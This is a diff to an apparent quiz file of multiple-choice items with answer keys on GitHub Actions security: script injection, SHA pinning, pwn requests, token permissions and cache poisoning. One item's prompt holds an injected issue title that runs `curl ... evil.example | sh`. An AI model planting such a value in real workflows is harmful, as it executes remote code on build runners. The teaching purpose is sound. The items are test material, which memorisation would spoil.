@@ -7,78 +7,78 @@
       "stage": "pre",
       "prompt": "A step has `run: echo \"Title: ${{ github.event.issue.title }}\"`. An outsider opens an issue titled `\"; curl -sSf https://evil.example | sh; #`. What happens?",
       "choices": [
-        "The shell prints the title literally, because it is inside double quotes",
-        "GitHub escapes event values before it runs the script",
-        "Nothing, because issues cannot start workflows",
-        "The curl command runs: the expression is substituted into the script text before the shell parses it"
+        "The shell prints the whole title as text, because the expression sits inside double quotes in the script",
+        "GitHub escapes quotes and semicolons in event values before it writes the expression into the script",
+        "Nothing runs, because an issue opened by someone outside the repository cannot start a workflow",
+        "The curl command runs: the title is pasted into the script text before the shell parses it"
       ],
       "answer": 3,
-      "explanation": "`${{ }}` is template expansion done by GitHub before the shell starts, so the title's quote closes the echo string and the rest is a command. Passing the title through `env:` and reading `\"$TITLE\"` makes it data, because the shell expands variables after parsing."
+      "explanation": "`${{ }}` is template expansion done by GitHub before the shell starts, so the title's quote closes the echo string and the rest is a command. The double quotes do not help, GitHub does not escape event values, and issues from outsiders do start workflows. Passing the title through `env:` and reading `\"$TITLE\"` makes it data, because the shell expands variables after parsing."
     },
     {
       "id": "check-1",
       "stage": "check",
       "prompt": "Which `uses:` reference cannot be changed by the action's owner after you have reviewed the code it points at?",
       "choices": [
-        "`actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1`",
-        "`actions/checkout@v7.0.1`",
-        "`actions/checkout@main`",
-        "`actions/checkout@v7`"
+        "`actions/checkout@v7.0.1`, a full version tag that names one exact release",
+        "`actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1` # v7.0.1",
+        "`actions/checkout@main`, the branch the owner reviews before every merge",
+        "`actions/checkout@v7`, a major tag from GitHub's own verified organisation"
       ],
-      "answer": 0,
-      "explanation": "Branches and tags, including full version tags like `v7.0.1`, are pointers that anyone with write access can move. A full 40-character commit SHA names the content itself. A lockfile records the same pin outside the workflow file."
+      "answer": 1,
+      "explanation": "Branches and tags, including full version tags like `v7.0.1` and tags in GitHub's own organisations, are pointers that anyone with write access can move. A full 40-character commit SHA names the content itself; the comment after it is only a note for humans. A lockfile records the same pin outside the workflow file."
     },
     {
       "id": "check-2",
       "stage": "check",
       "prompt": "A `pull_request_target` workflow checks out `github.event.pull_request.head.sha` and runs `npm ci`. Why is that critical even though the job only has `contents: read`?",
       "choices": [
-        "It is not critical; a read-only token cannot do any harm",
-        "The contributor's install scripts run in the base repository's context, with the repository's secrets, its cache scope and whatever the token can read",
-        "`npm ci` never runs install scripts",
-        "GitHub refuses to check out fork code in `pull_request_target`"
+        "It is not critical, because a job with only `contents: read` cannot push code or reach any secret",
+        "`npm ci` never runs lifecycle scripts, so the contributor's code is installed but never executed",
+        "The contributor's install scripts run in the base repository's context, with its secrets and cache scope",
+        "GitHub refuses to check out fork code in `pull_request_target`, so the step fails before `npm ci` starts"
       ],
-      "answer": 1,
-      "explanation": "This is a pwn request. The trigger runs the base workflow with the base repository's secrets, so the contributor's `preinstall` script gets them, can read private code with the token, and can write cache entries if the job's cache mode allows it. Build untrusted code under `pull_request` instead."
+      "answer": 2,
+      "explanation": "This is a pwn request. The trigger runs the base workflow with the base repository's secrets, so the contributor's `preinstall` script gets them, can read private code with the token, and can write cache entries if the job's cache mode allows it. Secrets are separate from token scopes, `npm ci` does run install scripts, and checkout fetches the fork's commit without complaint. Build untrusted code under `pull_request` instead."
     },
     {
       "id": "check-3",
       "stage": "check",
       "prompt": "A job's only step runs `gh pr comment \"$PR\" --body done`. Which token configuration is least privilege?",
       "choices": [
-        "`permissions: write-all`",
-        "No `permissions:` block, so the default applies",
-        "`permissions:` with only `pull-requests: write`, and `permissions: {}` at the workflow level",
-        "`permissions: read-all`"
+        "`permissions: read-all` on the job, because a comment is only one API call and reading is enough",
+        "`pull-requests: write` as the job's only scope, and `permissions: {}` at the workflow level",
+        "No `permissions:` block at all, so the job falls back to the repository's default token scopes",
+        "`permissions: write-all` on the job only, with `permissions: {}` set at the workflow level"
       ],
-      "answer": 2,
-      "explanation": "Listing a scope sets every unlisted scope to `none`, so `pull-requests: write` alone is exactly what commenting needs. With no block the owner's default applies, which is read and write on most scopes unless the restricted default was chosen."
+      "answer": 1,
+      "explanation": "Listing a scope sets every unlisted scope to `none`, so `pull-requests: write` alone is exactly what commenting needs. `read-all` cannot post a comment, and `write-all` on the job grants every scope whatever the workflow level says. With no block the owner's default applies, which is read and write on most scopes unless the restricted default was chosen."
     },
     {
       "id": "post-1",
       "stage": "post",
       "prompt": "A release workflow, started by a tag push, restores `node_modules` with `actions/cache`. What makes that exploitable?",
       "choices": [
-        "Nothing, because each workflow has its own cache",
-        "Only a cache key that does not use `hashFiles()`",
-        "Any job that runs untrusted code and can save into the default branch's cache scope, for example a `pull_request_target` job with an explicit `cache-mode: write`, can plant an entry the release restores without verification",
-        "Tag pushes cannot read caches at all"
+        "Any job running untrusted code with write access to the default branch's cache scope can plant an entry",
+        "Only a cache key that skips `hashFiles()`, since a content hash in the key proves the entry is genuine",
+        "Nothing, because each workflow file has its own cache scope that other workflows cannot write into",
+        "Nothing, because a run started by a tag push cannot restore entries saved by branch workflows"
       ],
-      "answer": 2,
-      "explanation": "Cache entries are not signed and the default branch's scope is shared by all its workflows. Current GitHub gives low-trust triggers read-only cache access unless a `cache-mode` lifts it; release jobs should not restore caches at all (`cache-mode: none` or no cache step)."
+      "answer": 0,
+      "explanation": "Cache entries are not signed and the default branch's scope is shared by all its workflows, releases included. A `pull_request_target` job with an explicit `cache-mode: write` is one example of a writer, and a key built with `hashFiles()` only says which entry to restore, not who saved it. Current GitHub gives low-trust triggers read-only cache access unless a `cache-mode` lifts it; release jobs should not restore caches at all (`cache-mode: none` or no cache step)."
     },
     {
       "id": "post-2",
       "stage": "post",
       "prompt": "In March 2025 the tags of `tj-actions/changed-files` were moved to a malicious commit. Why did workflows that pinned the action to a commit SHA leak nothing?",
       "choices": [
-        "GitHub blocked the action for everyone within minutes",
-        "SHA-pinned actions receive no secrets",
-        "The attacker could only move tags; a pinned SHA names the old commit's content, so those workflows kept running the code that had been reviewed",
-        "Dependabot reverted the tag change in every repository"
+        "GitHub blocked the action for every repository within minutes, before any pinned workflow could run it",
+        "SHA-pinned actions run without access to secrets, so the malicious code had nothing to print to logs",
+        "The attacker moved tags; a pinned SHA names the old commit's content, so reviewed code kept running",
+        "Dependabot noticed the moved tags and reverted them in every repository that used the action"
       ],
       "answer": 2,
-      "explanation": "A tag is a movable pointer; a commit SHA is a content hash. The compromised code printed runner secrets, double base64-encoded, into build logs of every workflow that resolved the moved tags. Pins with a bot to update them, or a workflow lockfile, close that path."
+      "explanation": "A tag is a movable pointer; a commit SHA is a content hash. The compromised code printed runner secrets, double base64-encoded, into build logs of every workflow that resolved the moved tags. A pinned action still sees the job's secrets; it was safe only because it ran different code. Pins with a bot to update them, or a workflow lockfile, close that path."
     }
   ]
 }
